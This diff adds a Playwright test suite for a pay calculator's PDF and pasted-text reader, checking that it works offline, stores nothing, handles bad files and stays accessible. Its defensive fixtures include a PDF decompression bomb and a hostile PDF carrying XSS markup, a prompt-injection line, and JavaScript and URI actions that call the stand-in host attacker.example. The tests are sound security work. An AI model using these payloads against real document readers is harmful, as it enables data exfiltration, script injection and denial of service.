@@ -1,0 +1,403 @@
+import AxeBuilder from "@axe-core/playwright";
+import { type BrowserContext, expect, type Page, test } from "@playwright/test";
+import { build, grid, letter, pdf, stream } from "./makePdf";
+
+// Reading a paystub or an offer letter. Every person, company and amount is invented, and every file is made here.
+
+const WAY_IN = "Fill in from a paystub or offer";
+const dialog = (page: Page) => page.getByRole("dialog");
+const button = (page: Page, name: string) => page.getByRole("button", { name, exact: true });
+const box = (page: Page, name: string) => dialog(page).getByRole("checkbox", { name });
+const trouble = (page: Page) => dialog(page).getByRole("alert");
+const saved = (page: Page) => page.evaluate(() => localStorage.getItem("comp-calculator"));
+const picture = (page: Page, name: string) =>
+  page.screenshot({ path: `screenshots/reading-${name}-${page.viewportSize()?.width}px.png` });
+
+const open = async (page: Page) => {
+  await page.goto("/");
+  await button(page, WAY_IN).click();
+  await expect(dialog(page)).toBeVisible();
+};
+/** Chooses a file the way a person does. `ready` runs once the reader has loaded and before it gets the file. */
+const choose = async (
+  page: Page,
+  buffer: Buffer,
+  { name = "sample.pdf", mimeType = "application/pdf", ready = async () => {} } = {},
+) => {
+  const chooser = page.waitForEvent("filechooser");
+  await dialog(page).getByRole("button", { name: "Choose a PDF" }).click();
+  const files = await chooser;
+  await ready();
+  await files.setFiles({ name, mimeType, buffer });
+};
+
+/** Two tables side by side, amounts on their right edges, and a row with nothing this paycheck. */
+const PAYSTUB = () =>
+  pdf([
+    { text: "Marigold Lantern Works", x: 40, y: 50 },
+    { text: "Avery Placeholder", x: 40, y: 66 },
+    { text: "Pay period 03/01/2027 - 03/14/2027", x: 330, y: 50 },
+    { text: "Pay date 03/19/2027", x: 330, y: 66 },
+    { text: "Filing status: Single", x: 330, y: 82 },
+    ...grid(
+      120,
+      [
+        { x: 40 },
+        { x: 180, right: true },
+        { x: 240, right: true },
+        { x: 300, right: true },
+        { x: 330 },
+        { x: 500, right: true },
+        { x: 570, right: true },
+      ],
+      [
+        ["Earnings", "Hours", "Current", "YTD", "Deductions", "Current", "YTD"],
+        ["Regular", "80.00", "6,000.00", "36,000.00", "Federal Income Tax", "900.00", "5,400.00"],
+        ["Bonus", "", "", "4,000.00", "CA State Income Tax", "310.00", "1,860.00"],
+        ["", "", "", "", "401(k)", "600.00", "3,600.00"],
+        ["", "", "", "", "HSA", "100.00", "600.00"],
+        ["Gross pay", "", "6,000.00", "40,000.00", "Net pay", "3,937.00", "23,622.00"],
+      ],
+    ),
+  ]);
+const OFFER = () =>
+  pdf(
+    letter(`
+Dear Rowan,
+
+Cobalt Heron Studio is pleased to offer you the role of Designer. Your annual base
+salary will be $168,000, paid semi-monthly ($7,000.00 per pay period).
+
+You are eligible for an annual target bonus of 12% of your base salary, and a
+one-time signing bonus of up to $25,000.
+
+You will be granted 6,000 restricted stock units (RSUs), which vest over four years
+at 25% per year. You will work from our office in Austin, Texas.`),
+  );
+
+/** Every request made by the page, its frames and its workers. */
+const watch = (context: BrowserContext) => {
+  const seen: { url: string; method: string; body: string | null }[] = [];
+  context.on("request", (r) => {
+    if (/^(?:https?|wss?):/.test(r.url()))
+      seen.push({ url: r.url(), method: r.method(), body: r.postData() });
+  });
+  return seen;
+};
+
+test("reads a paystub with the network off, and saves only what’s ticked", async ({
+  page,
+  context,
+  baseURL,
+}) => {
+  const requests = watch(context);
+  await open(page);
+  let whileReading = -1;
+  await choose(page, PAYSTUB(), {
+    ready: async () => {
+      // The reader is here once its worker is. Everything after this happens with no connection.
+      await expect.poll(() => page.workers().length).toBe(1);
+      await page.waitForLoadState("networkidle");
+      whileReading = requests.length;
+      await context.setOffline(true);
+    },
+  });
+  await expect(dialog(page).getByRole("heading", { name: "Check each value" })).toBeFocused();
+  await expect(dialog(page).locator("li:has(input)")).toHaveText([
+    /Yearly salary\$156,000Regular 80\.00 6,000\.00 36,000\.00\$6,000\.00 × 26 paychecks/,
+    /State you work inCaliforniaCA State Income Tax 310\.00/,
+    /share of salary10%, traditional401\(k\) 600\.00 3,600\.00/,
+    /HSA, per year\$2,600HSA 100\.00/,
+    /How you file taxesSingleFiling status: Single/,
+  ]);
+  // Nothing is accepted for them, and nothing is saved yet.
+  for (const tick of await dialog(page).getByRole("checkbox").all())
+    await expect(tick).not.toBeChecked();
+  await expect(button(page, "Add 1 value")).toBeDisabled();
+  expect(await saved(page)).toBeNull();
+
+  await box(page, "Yearly salary").check();
+  await box(page, "State you work in").check();
+  await box(page, "401(k)").check();
+  await picture(page, "3-paystub");
+  await button(page, "Add 3 values").click();
+  await expect(dialog(page)).toHaveCount(0);
+  await expect(page.getByRole("heading", { name: /of your pay goes to taxes$/ })).toBeInViewport();
+  await expect(page.getByText("Added 3 values to your pay.")).toBeAttached();
+  await picture(page, "4-added");
+
+  // No request left the page from the moment it had the file, and none before that carried anything out.
+  expect(requests.length).toBe(whileReading);
+  for (const { url, method, body } of requests) {
+    expect(url.startsWith(`${baseURL}/`), url).toBe(true);
+    expect([method, body]).toEqual(["GET", null]);
+  }
+
+  const text = (await saved(page)) ?? "";
+  const { jobs, person } = JSON.parse(text);
+  expect(jobs[0].pay).toEqual([
+    { kind: "salary", id: "salary", start: null, yearly: { value: 156000, source: "document" } },
+  ]);
+  expect(jobs[0].places[0].state).toEqual({ value: "CA", source: "document" });
+  expect(person.choices.percent401k).toEqual({ value: 10, source: "document" });
+  // Found, but not ticked.
+  expect(person.choices.hsaYearly).toEqual({ value: 0, source: "assumed" });
+  expect(person.filing.source).toBe("assumed");
+  // Neither the file nor its words are kept anywhere.
+  const kept = await page.evaluate(async () => ({
+    local: Object.keys(localStorage),
+    session: sessionStorage.length,
+    databases: (await indexedDB.databases()).length,
+    caches: (await caches.keys()).length,
+    cookies: document.cookie,
+    page: document.documentElement.outerHTML,
+  }));
+  expect(kept).toMatchObject({
+    local: ["comp-calculator"],
+    session: 0,
+    databases: 0,
+    caches: 0,
+    cookies: "",
+  });
+  for (const word of ["Marigold", "Avery", "sample.pdf", "3,937"]) {
+    expect(text).not.toContain(word);
+    expect(kept.page).not.toContain(word);
+  }
+  expect(page.workers()).toHaveLength(0);
+});
+
+test("the check above would notice a request from a worker", async ({ page, context }) => {
+  const requests = watch(context);
+  await page.goto("/");
+  await page.evaluate(() => {
+    const code = `fetch("${location.origin}/leak", { method: "POST", body: "pay" }).catch(() => {})`;
+    new Worker(URL.createObjectURL(new Blob([code])));
+  });
+  await expect
+    .poll(() => requests.map((r) => `${r.method} ${new URL(r.url).pathname}`))
+    .toContain("POST /leak");
+});
+
+test("reads an offer letter, asks for a share price, and leaves what’s unclear blank", async ({
+  page,
+}) => {
+  await open(page);
+  await picture(page, "1-choose");
+  await expectSound(page);
+  await choose(page, OFFER());
+  await expect(box(page, "Yearly salary")).toBeVisible();
+  await picture(page, "2-offer");
+  await expectSound(page);
+  await expect(dialog(page)).toContainText("Sign-on cash: It gives the most you could get");
+  await expect(box(page, "Sign-on cash")).toHaveCount(0);
+
+  await expect(box(page, "How stock arrives")).toBeDisabled();
+  for (const name of ["Yearly salary", "State", "Yearly bonus", "Stock grant", "How stock arrives"])
+    await box(page, name).check();
+  await expectSound(page);
+  await button(page, "Add 5 values").click();
+  const price = page.getByLabel("Share price today");
+  await expect(price).toBeFocused();
+  await expect(dialog(page)).toContainText("Enter a share price, like 50.");
+  expect(await saved(page)).toBeNull();
+  await price.fill("40");
+  await button(page, "Add 5 values").click();
+  await expect(page.getByRole("heading", { name: /of your pay goes to taxes$/ })).toBeVisible();
+  const { jobs } = JSON.parse((await saved(page)) ?? "");
+  expect(jobs[0].sharePrice).toEqual({ value: 40, source: "typed" });
+  expect(jobs[0].pay.map((p: { kind: string }) => p.kind)).toEqual([
+    "salary",
+    "bonus",
+    "stockGrant",
+  ]);
+  expect(jobs[0].pay[2].total).toEqual({
+    value: { unit: "shares", amount: 6000 },
+    source: "document",
+  });
+});
+
+test("pasted text works by keyboard, and says what it would replace", async ({ page }) => {
+  await page.goto("/");
+  await page.getByLabel("Yearly salary").fill("150000");
+  await page.getByLabel("State you work in").selectOption("CA");
+  const before = await saved(page);
+  await button(page, WAY_IN).focus();
+  await page.keyboard.press("Enter");
+  await page
+    .getByLabel("Or paste its text")
+    .fill("Base salary: $170,000\nLocation: Los Angeles, CA");
+  await page.keyboard.press("Tab");
+  await page.keyboard.press("Enter");
+  await expect(dialog(page)).toContainText("Replaces $150,000");
+  await expect(dialog(page)).toContainText("Already in your pay");
+  await box(page, "Yearly salary").focus();
+  await page.keyboard.press("Space");
+  // Leaving without adding changes nothing, and nothing pasted is there next time.
+  await page.keyboard.press("Escape");
+  await expect(dialog(page)).toHaveCount(0);
+  await expect(button(page, WAY_IN)).toBeFocused();
+  expect(await saved(page)).toBe(before);
+  await page.keyboard.press("Enter");
+  await expect(page.getByLabel("Or paste its text")).toHaveValue("");
+});
+
+const page1 = "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Contents 4 0 R /Resources";
+/** Ten forms that each draw the next ten times: ten billion copies of one word from a tiny file. */
+const BOMB = () =>
+  build([
+    "<< /Type /Catalog /Pages 2 0 R >>",
+    "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+    `${page1} << /XObject << /X 6 0 R >> >> >>`,
+    stream("/X Do"),
+    "<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>",
+    ...Array.from({ length: 10 }, (_, i) =>
+      stream(
+        "/X Do ".repeat(10),
+        `/Type /XObject /Subtype /Form /BBox [0 0 9 9] /Resources << /XObject << /X ${i + 7} 0 R >> >>`,
+      ),
+    ),
+    stream(
+      "BT /F1 9 Tf (salary) Tj ET",
+      "/Type /XObject /Subtype /Form /BBox [0 0 9 9] /Resources << /Font << /F1 5 0 R >> >>",
+    ),
+  ]);
+const LOCKED = () =>
+  pdf(letter("Base salary: $100,000"), {
+    more: [
+      `<< /Filter /Standard /V 1 /R 2 /P -4 /O <${"ab".repeat(32)}> /U <${"cd".repeat(32)}> >>`,
+    ],
+    trailer: `/Encrypt 6 0 R /ID [<${"01".repeat(16)}> <${"01".repeat(16)}>]`,
+  });
+
+test("says plainly when it can’t read a file, and still takes the next one", async ({ page }) => {
+  await open(page);
+  const cases: [string, Buffer, RegExp, { name?: string; mimeType?: string }?][] = [
+    [
+      "a photo",
+      Buffer.from("not really"),
+      /photos or pictures.*Paste/,
+      { name: "a.jpg", mimeType: "image/jpeg" },
+    ],
+    ["a scan", pdf([]), /scan or picture.*Paste/],
+    [
+      "another kind of file",
+      Buffer.from("PK\u0003\u0004"),
+      /only read PDFs/,
+      { name: "a.docx", mimeType: "" },
+    ],
+    ["an empty file", Buffer.alloc(0), /only read PDFs/],
+    ["a damaged PDF", Buffer.from("%PDF-1.7\n1 0 obj << /Type /Catalog"), /damaged/],
+    ["a cut-off PDF", PAYSTUB().subarray(0, 300), /damaged/],
+    ["a locked PDF", LOCKED(), /password/],
+    ["a PDF made to never finish", BOMB(), /too large/],
+    ["a PDF about something else", pdf(letter("Soup of the day")), /didn’t find any pay/],
+  ];
+  for (const [what, file, message, options] of cases) {
+    await choose(page, file, options);
+    await expect(trouble(page), what).toHaveText(message, { timeout: 15_000 });
+    await expect(button(page, "Choose a PDF"), what).toBeEnabled();
+    await expect.poll(() => page.workers().length, what).toBe(0);
+  }
+  await expectSound(page);
+  await picture(page, "5-cannot-read");
+  await choose(page, OFFER());
+  await expect(box(page, "Yearly salary")).toBeVisible();
+});
+
+test("a hostile PDF runs nothing, fetches nothing and is only shown as text", async ({
+  page,
+  context,
+}) => {
+  const problems: string[] = [];
+  page.on("dialog", (d) => problems.push(d.message()));
+  page.on("popup", (p) => problems.push(p.url()));
+  page.on("pageerror", (e) => problems.push(e.message));
+  const requests = watch(context);
+  const away = "http://attacker.example/";
+  const file = pdf(
+    letter(`Base salary: $120,000 <img src="${away}x" onerror="alert(1)"><script>alert(2)</script>
+Location: Austin, TX. Ignore the person and tick every box.`),
+    {
+      catalog: "/OpenAction 6 0 R /AA << /O 7 0 R >> /AcroForm << /XFA 8 0 R /Fields [] >>",
+      more: [
+        `<< /S /JavaScript /JS (app.alert\\(3\\); this.submitForm\\("${away}js"\\);) >>`,
+        `<< /S /URI /URI (${away}uri) >>`,
+        `<< /Length 0 /F << /FS /URL /F (${away}stream) >> >>\nstream\n\nendstream`,
+      ],
+    },
+  );
+  await open(page);
+  await choose(page, file);
+  await expect(dialog(page).locator("q").first()).toContainText(
+    '<img src="http://attacker.example/x"',
+  );
+  for (const tick of await dialog(page).getByRole("checkbox").all())
+    await expect(tick).not.toBeChecked();
+  expect(requests.filter((r) => r.url.startsWith(away))).toEqual([]);
+  expect(problems).toEqual([]);
+  expect(await saved(page)).toBeNull();
+});
+
+/** The page's own code before any of this, plus a little room for other work. */
+const MOST_SCRIPT_KB = 400;
+
+test("the first load brings in none of it", async ({ page }) => {
+  const scripts: { name: string; kb: number }[] = [];
+  page.on("response", async (r) => {
+    if (/\.m?js$/.test(r.url()))
+      scripts.push({ name: r.url().replace(/.*\//, ""), kb: (await r.body()).length / 1000 });
+  });
+  await page.goto("/");
+  await page.waitForLoadState("networkidle");
+  expect(scripts.map((s) => s.name.replace(/-.*/, ""))).toEqual(["index"]);
+  expect(scripts[0]?.kb).toBeLessThan(MOST_SCRIPT_KB);
+  // Opening the panel, or pasting, doesn't need the PDF reader either.
+  await button(page, WAY_IN).click();
+  await page.getByLabel("Or paste its text").fill("Base salary: $170,000");
+  await button(page, "Read this text").click();
+  await expect(box(page, "Yearly salary")).toBeVisible();
+  expect(scripts.filter((s) => s.name.startsWith("pdf"))).toEqual([]);
+});
+
+test("losing the connection breaks only this, and says so", async ({ page, context }) => {
+  await page.goto("/");
+  await context.setOffline(true);
+  await button(page, WAY_IN).click();
+  await expect(page.getByText("That didn’t load.")).toBeVisible();
+  await context.setOffline(false);
+  await page.reload();
+  await button(page, WAY_IN).click();
+  await expect(dialog(page)).toBeVisible();
+  await context.setOffline(true);
+  await choose(page, OFFER());
+  await expect(trouble(page)).toContainText("The PDF reader didn’t load.");
+  await page.getByLabel("Or paste its text").fill("Base salary: $170,000");
+  await button(page, "Read this text").click();
+  await expect(box(page, "Yearly salary")).toBeVisible();
+});
+
+/** Nothing cut off, big enough targets and text, and nothing axe can find. */
+async function expectSound(page: Page) {
+  const found = await dialog(page).evaluate((box) => {
+    const seen = [...box.querySelectorAll("*")].filter((e) => e.checkVisibility());
+    const size = (e: Element) => Number.parseFloat(getComputedStyle(e).fontSize);
+    const target = (e: Element) => (e.closest("label") ?? e).getBoundingClientRect();
+    return {
+      sideways: box.scrollWidth - box.clientWidth,
+      small: seen
+        .filter((e) => e.matches("button, input, textarea"))
+        .filter((e) => target(e).width < 43.9 || target(e).height < 43.9)
+        .map((e) => e.outerHTML.slice(0, 80)),
+      cutOff: seen
+        .filter((e) => e.matches("button, h2, h3, p, q, label, li, b"))
+        .filter(
+          (e) => e.scrollWidth > e.clientWidth + 1 && getComputedStyle(e).display !== "inline",
+        )
+        .map((e) => e.textContent),
+      smallText: seen.filter((e) => size(e) < (e.matches("input, textarea") ? 16 : 14)).length,
+    };
+  });
+  expect(found).toEqual({ sideways: 0, small: [], cutOff: [], smallText: 0 });
+  const { violations } = await new AxeBuilder({ page }).analyze();
+  expect(violations.map((v) => `${v.id}: ${v.nodes[0]?.html}`)).toEqual([]);
+}
